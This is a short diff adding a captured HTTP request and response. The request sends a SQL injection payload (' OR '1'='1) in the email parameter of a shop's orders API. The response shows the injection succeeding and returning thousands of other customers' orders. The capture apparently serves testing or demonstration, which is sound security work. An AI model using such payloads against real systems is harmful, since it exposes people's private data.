@@ -1,0 +1,11 @@
+GET /api/orders?email=x'%20OR%20'1'='1 HTTP/1.1
+Host: shop.example.com
+Accept: application/json
+User-Agent: curl/8.9.1
+Cookie: session=ana
+
+HTTP/1.1 200 OK
+Content-Type: application/json
+Date: Thu, 25 Dec 2025 10:14:03 GMT
+
+{"count":4812,"orders":[{"id":1,"email":"luis@example.com","total":"84.10"},{"id":2,"email":"marta@example.com","total":"19.99"},{"id":3,"email":"ivan@example.com","total":"240.00"}]}
